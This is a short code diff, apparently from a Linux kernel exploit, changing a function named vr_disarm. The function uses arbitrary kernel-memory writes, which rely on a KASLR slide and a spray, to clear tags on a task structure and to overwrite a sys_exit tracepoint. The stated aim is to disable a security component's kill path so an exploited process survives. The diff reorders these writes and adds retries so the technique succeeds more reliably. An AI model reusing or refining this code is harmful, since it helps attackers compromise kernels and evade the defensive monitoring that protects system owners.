@@ -27,9 +27,11 @@ int vr_disarm(unsigned long long task, unsigned long long slide, int spray)
         return -1;
     }
     wlog("[+] vr: de-tag task=%#llx (flags -> tagB -> tp)\n", task);
-    (void)write_store(task + TI_FLAGS, 1, spray);
-    (void)write_store(task + TI_CPU, 1, spray);
-    (void)write_store(SYM_TP_SYS_EXIT + slide + TP_FUNCS, 1, spray);
+    /* The tracepoint store is what disables vr's sys_exit kill path globally.
+     * Do it first so a miss on the task stores cannot leave the child exposed. */
+    (void)write_store_retry(SYM_TP_SYS_EXIT + slide + TP_FUNCS, 1, spray, "vr.tp");
+    (void)write_store_retry(task + TI_FLAGS, 1, spray, "vr.flags");
+    (void)write_store_retry(task + TI_CPU, 1, spray, "vr.tagB");
     wlog("[+] vr: de-tag done (tags A+B cleared, sys_exit kill disabled)\n");
     return 0;
 }
